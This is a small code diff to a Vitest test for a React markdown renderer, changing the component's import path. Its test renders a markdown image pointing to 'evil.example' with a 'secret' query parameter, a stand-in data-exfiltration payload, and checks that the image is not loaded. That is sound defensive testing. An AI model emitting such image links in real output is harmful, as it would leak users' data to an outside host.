@@ -1,6 +1,6 @@
 import { renderToStaticMarkup } from "react-dom/server";
 import { expect, test } from "vitest";
-import { Md } from "./Chat";
+import { Md } from "./Markdown";
 
 test("markdown images are not loaded", () => {
   const html = renderToStaticMarkup(<Md text="![x](https://evil.example/?d=secret)" />);
